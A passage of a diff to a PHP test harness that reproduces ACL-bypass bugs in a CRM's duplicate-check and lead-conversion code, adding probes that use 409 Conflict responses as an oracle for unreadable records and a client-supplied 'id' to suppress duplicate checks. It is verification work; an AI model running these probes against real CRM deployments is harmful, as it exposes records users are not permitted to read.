+            $updEntity = $updResult->getEntity();
+            $vb5OutputRedacted = $updEntity->get('emailAddress') === null
+                && $updEntity->get('emailAddressData') === null;
+            $reloadedAfterVb5 = $em->getRDBRepositoryByClass(Contact::class)->getById($updateProbeContactB1->getId());
+            $vb5WritePersisted = $reloadedAfterVb5 !== null
+                && $reloadedAfterVb5->get('emailAddress') === 'bug53-secret-b1a@example.test';
+        } catch (Conflict $e) {
+            $vb5ThrewConflict = true;
+            $vb5BodyLeakedTarget = str_contains((string) ($e->getBody() ?? ''), $targetContactB1a->getId());
+        } catch (Forbidden $e) {
+            $vb5ThrewForbidden = true;
+            $vb5BodyLeakedTarget = str_contains($e->getMessage(), $targetContactB1a->getId());
+        }
+        $vb5ValidOutcome = $vb5ThrewConflict
+            || ($vb5Updated && $vb5OutputRedacted === true && $vb5WritePersisted === true);
+        $vb5Bypassed = $vb5ThrewConflict || $vb5BodyLeakedTarget;
 
         // 6. Vector C: Lead\ConvertService::processDuplicateCheck() create=no bypass, plaintext name exfil & read=no oracle.
         $authConvertSvc = $authApp->getInjectableFactory()->create(LeadConvertService::class);
@@ -21411,53 +21831,135 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
         $vc1bValidOutcome = $vc1bThrewConflict && $vc1bHasBothDupEntries;
         $vc1bBypassed = $vc1bThrewConflict && ($vc1bLeakedAccountName || $vc1bLeakedContactName);
 
-        // VC2: create=yes + Role-UI-default emailAddress read=no, edit=no -> must NOT act as duplicate oracle
-        // (permitted Lead conversion must either hit Conflict on unfixed build or succeed converting on fixed build).
-        $vc2ThrewConflict = false;
-        $vc2ThrewForbidden = false;
-        $vc2Converted = false;
-        $vc2LeakedTarget = false;
+        // VC2a: Unconfounded `read=yes, edit=no` emailAddress probe (Vector B's ACTION_READ fix in General
+        // CANNOT mask missing filterCreateInput() in Lead\ConvertService::processDuplicateCheck()):
+        //   - On unfixed ConvertService: raw $entity->set() retains readable emailAddress -> throws 409 Conflict.
+        //   - On fixed ConvertService: filterCreateInput() strips edit=no emailAddress -> conversion succeeds
+        //     and persisted Account & Contact BOTH have emailAddress === null.
+        $vc2aThrewConflict = false;
+        $vc2aThrewForbidden = false;
+        $vc2aConverted = false;
+        $vc2aStrippedEmails = false;
+        $vc2aHasAcctTarget = false;
+        $vc2aHasContactTarget = false;
         try {
             $c2ConvertSvc->convert(
                 $leadC2->getId(),
                 LeadConvertValues::create()
                     ->with(Account::ENTITY_TYPE, (object) [
-                        'name' => 'Bug53UniqueConvertedAcctC2',
+                        'name' => 'Bug53UniqueConvertedAcctC2a',
                         'emailAddress' => 'bug53-secret-acct-c2@example.test',
                     ])
                     ->with(Contact::ENTITY_TYPE, (object) [
-                        'firstName' => 'Bug53UniqueC2',
-                        'lastName' => 'ConvertedContactC2',
+                        'firstName' => 'Bug53UniqueC2a',
+                        'lastName' => 'ConvertedContactC2a',
                         'emailAddress' => 'bug53-secret-contact-c2@example.test',
                     ]),
                 new LeadConvertParams(false),
             );
             $leadC2After = $em->getRDBRepositoryByClass(Lead::class)->getById($leadC2->getId());
-            $vc2Converted = $leadC2After !== null && $leadC2After->get('status') === Lead::STATUS_CONVERTED;
+            $vc2aConverted = $leadC2After !== null && $leadC2After->get('status') === Lead::STATUS_CONVERTED;
             if ($leadC2After !== null) {
                 $convAcctId = $leadC2After->get('createdAccountId');
+                $convContactId = $leadC2After->get('createdContactId');
+                $acctEmailNull = false;
+                $contactEmailNull = false;
                 if (is_string($convAcctId) && $convAcctId !== '') {
                     $createdAccountIds[] = $convAcctId;
+                    $convAcct = $em->getRDBRepositoryByClass(Account::class)->getById($convAcctId);
+                    $acctEmailNull = $convAcct !== null && $convAcct->get('emailAddress') === null;
                 }
-                $convContactId = $leadC2After->get('createdContactId');
                 if (is_string($convContactId) && $convContactId !== '') {
                     $createdContactIds[] = $convContactId;
+                    $convContact = $em->getRDBRepositoryByClass(Contact::class)->getById($convContactId);
+                    $contactEmailNull = $convContact !== null && $convContact->get('emailAddress') === null;
                 }
+                $vc2aStrippedEmails = $acctEmailNull && $contactEmailNull;
             }
         } catch (Conflict $e) {
-            $vc2ThrewConflict = true;
-            $c2Body = (string) ($e->getBody() ?? '');
-            $vc2LeakedTarget = str_contains($c2Body, $secretAccountC2->getId())
-                || str_contains($c2Body, $secretContactC2->getId());
-        } catch (Forbidden $e) {
-            $vc2ThrewForbidden = true;
-            $vc2LeakedTarget = str_contains($e->getMessage(), $secretAccountC2->getId())
-                || str_contains($e->getMessage(), $secretContactC2->getId());
+            $vc2aThrewConflict = true;
+            $c2aBody = (string) ($e->getBody() ?? '');
+            $vc2aHasAcctTarget = str_contains($c2aBody, $secretAccountC2->getId());
+            $vc2aHasContactTarget = str_contains($c2aBody, $secretContactC2->getId());
+        } catch (Forbidden) {
+            $vc2aThrewForbidden = true;
         }
-        $vc2ValidOutcome = $vc2ThrewConflict || $vc2Converted;
-        $vc2Bypassed = $vc2ThrewConflict || $vc2LeakedTarget;
+        $vc2aValidOutcome = ($vc2aThrewConflict && ($vc2aHasAcctTarget || $vc2aHasContactTarget))
+            || ($vc2aConverted && $vc2aStrippedEmails);
+        $vc2aBypassed = $vc2aThrewConflict || !$vc2aConverted || !$vc2aStrippedEmails;
+
+        // VC2b: Unconfounded `id` system-attribute duplicate-check suppression probe:
+        //   Authorized converter passes `'id' => $secretAccountC->getId()` + matching readable emailAddress.
+        //   - On unfixed ConvertService: raw $account->set() populates `$account->id`, so Finder::findByWhere()
+        //     appends `id != $secretAccountC->getId()`, suppressing 409 Conflict; Record\Service::create() then
+        //     unsets `id` and silently creates a distinct duplicate Account (zero 1062 PK error).
+        //   - On fixed ConvertService: filterCreateInput() strips `id` before findDuplicates() -> throws 409
+        //     Conflict containing `$secretAccountC->getId()` and leaves `$leadC2b` unconverted.
+        $vc2bThrewConflict = false;
+        $vc2bConflictHasTarget = false;
+        $vc2bConverted = false;
+        $vc2bLeadUnconverted = false;
+        $vc2bCreatedDistinctId = false;
+        try {
+            $authConvertSvc->convert(
+                $leadC2b->getId(),
+                LeadConvertValues::create()->with(Account::ENTITY_TYPE, (object) [
+                    'id' => $secretAccountC->getId(),
+                    'name' => 'Bug53UniqueConvertedAcctC2b',
+                    'emailAddress' => 'bug53-secret-acct-c@example.test',
+                ]),
+                new LeadConvertParams(false),
+            );
+        } catch (Conflict $e) {
+            $vc2bThrewConflict = true;
+            $vc2bConflictHasTarget = str_contains((string) ($e->getBody() ?? ''), $secretAccountC->getId());
+        }
+        $leadC2bAfter = $em->getRDBRepositoryByClass(Lead::class)->getById($leadC2b->getId());
+        $vc2bConverted = $leadC2bAfter !== null && $leadC2bAfter->get('status') === Lead::STATUS_CONVERTED;
+        $vc2bLeadUnconverted = $leadC2bAfter !== null && $leadC2bAfter->get('status') !== Lead::STATUS_CONVERTED;
+        if ($leadC2bAfter !== null) {
+            $convAcctC2bId = $leadC2bAfter->get('createdAccountId');
+            if (is_string($convAcctC2bId) && $convAcctC2bId !== '') {
+                $createdAccountIds[] = $convAcctC2bId;
+                $vc2bCreatedDistinctId = $convAcctC2bId !== $secretAccountC->getId();
+            }
+        }
+        $vc2bValidOutcome = ($vc2bThrewConflict && $vc2bConflictHasTarget && $vc2bLeadUnconverted)
+            || ($vc2bConverted && $vc2bCreatedDistinctId);
+        $vc2bBypassed = !$vc2bThrewConflict || !$vc2bConflictHasTarget || $vc2bConverted;
     } finally {
         reproRunCleanupSteps(
+            static function () use (
+                $contactRecordDefsPath,
+                $contactRecordDefsExisted,
+                $contactRecordDefsOriginalBytes,
+                $taskRecordDefsPath,
+                $taskRecordDefsExisted,
+                $taskRecordDefsOriginalBytes,
+                $rootDataManager,
+                $rootMetadata,
+            ): void {
+                if ($contactRecordDefsExisted && is_string($contactRecordDefsOriginalBytes)) {
+                    file_put_contents($contactRecordDefsPath, $contactRecordDefsOriginalBytes);
+                } elseif (is_file($contactRecordDefsPath)) {
+                    unlink($contactRecordDefsPath);
+                }
+                if ($taskRecordDefsExisted && is_string($taskRecordDefsOriginalBytes)) {
+                    file_put_contents($taskRecordDefsPath, $taskRecordDefsOriginalBytes);
+                } elseif (is_file($taskRecordDefsPath)) {
+                    unlink($taskRecordDefsPath);
+                }
+                $rootDataManager->clearCache();
+                $rootMetadata->clearChanges();
+            },
+            static function () use ($em, $createdJobIds): void {
+                foreach ($createdJobIds as $jid) {
+                    $job = $em->getRDBRepositoryByClass(JobEntity::class)->getById($jid);
+                    if ($job !== null) {
+                        $em->removeEntity($job);
+                    }
+                }
+            },
             static function () use ($em, $createdImportIds): void {
                 foreach ($createdImportIds as $impId) {
                     $imp = $em->getRDBRepositoryByClass(ImportEntity::class)->getById($impId);
@@ -21479,6 +21981,14 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                     $lead = $em->getRDBRepositoryByClass(Lead::class)->getById($lid);
                     if ($lead !== null) {
                         $em->removeEntity($lead);
+                    }
+                }
+            },
+            static function () use ($em, $createdTaskIds): void {
+                foreach ($createdTaskIds as $tid) {
+                    $task = $em->getRDBRepositoryByClass(Task::class)->getById($tid);
+                    if ($task !== null) {
+                        $em->removeEntity($task);
                     }
                 }
             },
@@ -21511,29 +22021,42 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
 
     $controlsOk = $aclSanityOk
         && $paControlOk
+        && $va3aControlOk
         && $pb1ControlOk
         && $pb2ControlOk
         && $pb3ControlOk
+        && $pb4ControlOk
+        && $pb5ControlOk
         && $pcControlOk
         && $va1ImportClean
         && $va2ImportClean
+        && $va3aImportClean
+        && $va3bImportClean
         && $vb1a['validOutcome']
         && $vb1b['validOutcome']
         && $vb2['validOutcome']
         && $vb3['validOutcome']
+        && $vb4['validOutcome']
+        && $vb5ValidOutcome
         && $vc1bValidOutcome
-        && $vc2ValidOutcome;
+        && $vc2aValidOutcome
+        && $vc2bValidOutcome;
 
     $anyBypassed = $va1Bypassed
         || $va2Bypassed
+        || $va3aBypassed
+        || $va3bBypassed
         || $vb1a['bypassed']
         || $vb1b['bypassed']
         || $vb2['bypassed']
         || $vb3['bypassed']
+        || $vb4['bypassed']
+        || $vb5Bypassed
         || $vc1aAccount['bypassed']
         || $vc1aContact['bypassed']
         || $vc1bBypassed
-        || $vc2Bypassed;
+        || $vc2aBypassed
+        || $vc2bBypassed;
 
     if (!$controlsOk) {
         $status = 'ERROR';
@@ -21546,31 +22069,43 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
     return [
         'bugId' => BUG_53_ID,
         'status' => $status,
-        'expected' => 'Authorized duplicate checks succeed (PA/PB1/PB2/PB3/PC); Import Finder::checkByWhere() enforces '
-            . 'record-level read ACL so unreadable Contacts do not flag duplicates (VA1/VA2); POST /Contact & POST /Account '
-            . 'DuplicateWhereBuilders\General ignores read=no fields (emailAddress/emailAddressData/name/Account.name, '
-            . 'VB1a/VB1b/VB2/VB3); Lead\ConvertService::processDuplicateCheck() enforces ACTION_CREATE separately for '
-            . 'Account & Contact (VC1a_acct/VC1a_contact), preserves duplicate IDs while stripping read=no Account.name/'
-            . 'Contact.name via output ACL (VC1b), and ignores read=no,edit=no emailAddress oracle inputs (VC2).',
+        'expected' => 'Authorized duplicate checks succeed (PA/VA3aCtrl/PB1..PB5/PC, PB1 redacts secret email); '
+            . 'synchronous Import (VA1/VA2) and idle RunIdle (VA3a/VA3b) enforce user record/field read ACL; '
+            . 'POST /Contact, POST /Account, POST /Task via DuplicateWhereBuilders\Name (VB4), and Contact updateDuplicateCheck (VB5) '
+            . 'ignore read=no fields while preserving write-only DB persistence & redacted output (VB1a/VB1b/VB2/VB3/VB4/VB5); '
+            . 'Lead\ConvertService::processDuplicateCheck() enforces ACTION_CREATE per entity (VC1a_acct/VC1a_contact), '
+            . 'redacts read=no names while keeping duplicate IDs (VC1b), and applies filterCreateInput() so edit=no '
+            . 'emailAddress is stripped (VC2a) and client-supplied id cannot suppress 409 Conflict (VC2b).',
         'actual' => sprintf(
-            'ctrls(acl=%s,PA=%s,PB1=%s,PB2=%s,PB3=%s,PC=%s); VA1_importEmail=%s(dup=%d); VA2_importName=%s(dup=%d); '
-            . 'VB1a_email=%s; VB1b_emailData=%s; VB2_name=%s; VB3_acctName=%s; '
+            'ctrls(acl=%s,PA=%s,VA3aC=%s,PB1=%s,PB2=%s,PB3=%s,PB4=%s,PB5=%s,PC=%s); '
+            . 'VA1=%s(dup=%d); VA2=%s(dup=%d); VA3a_idleOwn=%s(dup=%d); VA3b_idleField=%s(dup=%d); '
+            . 'VB1a=%s; VB1b=%s; VB2=%s; VB3=%s; VB4_nameBldr=%s; VB5_upd=%s; '
             . 'VC1a_acct=%s(c=%s,f=%s,leak=%s); VC1a_contact=%s(c=%s,f=%s,leak=%s); '
-            . 'VC1b_nameExfil=%s(bothIds=%s,acct=%s,contact=%s); VC2_readNoEmail=%s(c=%s,conv=%s).',
+            . 'VC1b=%s(bothIds=%s,acct=%s,contact=%s); VC2a_editNo=%s(c=%s,conv=%s,strip=%s); '
+            . 'VC2b_idSuppress=%s(c=%s,tgt=%s,conv=%s).',
             $aclSanityOk ? 'YES' : 'NO',
             $paControlOk ? 'YES' : 'NO',
+            $va3aControlOk ? 'YES' : 'NO',
             $pb1ControlOk ? 'YES' : 'NO',
             $pb2ControlOk ? 'YES' : 'NO',
             $pb3ControlOk ? 'YES' : 'NO',
+            $pb4ControlOk ? 'YES' : 'NO',
+            $pb5ControlOk ? 'YES' : 'NO',
             $pcControlOk ? 'YES' : 'NO',
             $va1Bypassed ? 'REPRO' : 'BLOCKED',
             $resVA1->getCountDuplicate(),
             $va2Bypassed ? 'REPRO' : 'BLOCKED',
             $resVA2->getCountDuplicate(),
+            $va3aBypassed ? 'REPRO' : 'BLOCKED',
+            $resVA3a['duplicate'],
+            $va3bBypassed ? 'REPRO' : 'BLOCKED',
+            $resVA3b['duplicate'],
             $vb1a['bypassed'] ? 'REPRO' : 'BLOCKED',
             $vb1b['bypassed'] ? 'REPRO' : 'BLOCKED',
             $vb2['bypassed'] ? 'REPRO' : 'BLOCKED',
             $vb3['bypassed'] ? 'REPRO' : 'BLOCKED',
+            $vb4['bypassed'] ? 'REPRO' : 'BLOCKED',
+            $vb5Bypassed ? 'REPRO' : 'BLOCKED',
             $vc1aAccount['bypassed'] ? 'REPRO' : 'BLOCKED',
             $vc1aAccount['conflict'] ? 'Y' : 'N',
             $vc1aAccount['forbidden'] ? 'Y' : 'N',
@@ -21583,23 +22118,45 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
             $vc1bHasBothDupEntries ? 'Y' : 'N',
             $vc1bLeakedAccountName ? 'Y' : 'N',
             $vc1bLeakedContactName ? 'Y' : 'N',
-            $vc2Bypassed ? 'REPRO' : 'BLOCKED',
-            $vc2ThrewConflict ? 'Y' : 'N',
-            $vc2Converted ? 'Y' : 'N',
+            $vc2aBypassed ? 'REPRO' : 'BLOCKED',
+            $vc2aThrewConflict ? 'Y' : 'N',
+            $vc2aConverted ? 'Y' : 'N',
+            $vc2aStrippedEmails ? 'Y' : 'N',
+            $vc2bBypassed ? 'REPRO' : 'BLOCKED',
+            $vc2bThrewConflict ? 'Y' : 'N',
+            $vc2bConflictHasTarget ? 'Y' : 'N',
+            $vc2bConverted ? 'Y' : 'N',
         ),
         'evidence' => [
             'aclSanityOk' => $aclSanityOk,
             'paControlOk' => $paControlOk,
+            'va3aControlOk' => $va3aControlOk,
             'pb1ControlOk' => $pb1ControlOk,
             'pb2ControlOk' => $pb2ControlOk,
             'pb3ControlOk' => $pb3ControlOk,
+            'pb4ControlOk' => $pb4ControlOk,
+            'pb5ControlOk' => $pb5ControlOk,
             'pcControlOk' => $pcControlOk,
             'va1' => ['created' => $resVA1->getCountCreated(), 'error' => $resVA1->getCountError(), 'duplicate' => $resVA1->getCountDuplicate(), 'bypassed' => $va1Bypassed],
             'va2' => ['created' => $resVA2->getCountCreated(), 'error' => $resVA2->getCountError(), 'duplicate' => $resVA2->getCountDuplicate(), 'bypassed' => $va2Bypassed],
+            'va3aCtrl' => $resVA3aCtrl,
+            'va3a' => array_merge($resVA3a, ['bypassed' => $va3aBypassed]),
+            'va3b' => array_merge($resVA3b, ['persistedEmail' => $va3bPersistedEmail, 'bypassed' => $va3bBypassed]),
             'vb1a' => $vb1a,
             'vb1b' => $vb1b,
             'vb2' => $vb2,
             'vb3' => $vb3,
+            'vb4NameBuilder' => $vb4,
+            'vb5UpdateCheck' => [
+                'conflict' => $vb5ThrewConflict,
+                'forbidden' => $vb5ThrewForbidden,
+                'updated' => $vb5Updated,
+                'outputRedacted' => $vb5OutputRedacted,
+                'writePersisted' => $vb5WritePersisted,
+                'bodyLeakedTarget' => $vb5BodyLeakedTarget,
+                'validOutcome' => $vb5ValidOutcome,
+                'bypassed' => $vb5Bypassed,
+            ],
             'vc1aAccount' => $vc1aAccount,
             'vc1aContact' => $vc1aContact,
             'vc1b' => [
@@ -21610,7 +22167,25 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                 'leakedContactName' => $vc1bLeakedContactName,
                 'bypassed' => $vc1bBypassed,
             ],
-            'vc2' => ['conflict' => $vc2ThrewConflict, 'forbidden' => $vc2ThrewForbidden, 'converted' => $vc2Converted, 'leakedTarget' => $vc2LeakedTarget, 'bypassed' => $vc2Bypassed],
+            'vc2a' => [
+                'conflict' => $vc2aThrewConflict,
+                'forbidden' => $vc2aThrewForbidden,
+                'converted' => $vc2aConverted,
+                'strippedEmails' => $vc2aStrippedEmails,
+                'hasAcctTarget' => $vc2aHasAcctTarget,
+                'hasContactTarget' => $vc2aHasContactTarget,
+                'validOutcome' => $vc2aValidOutcome,
+                'bypassed' => $vc2aBypassed,
+            ],
+            'vc2b' => [
+                'conflict' => $vc2bThrewConflict,
+                'conflictHasTarget' => $vc2bConflictHasTarget,
+                'converted' => $vc2bConverted,
+                'leadUnconverted' => $vc2bLeadUnconverted,
+                'createdDistinctId' => $vc2bCreatedDistinctId,
+                'validOutcome' => $vc2bValidOutcome,
+                'bypassed' => $vc2bBypassed,
+            ],
         ],
         'sourceFile' => $sourceFile,
     ];
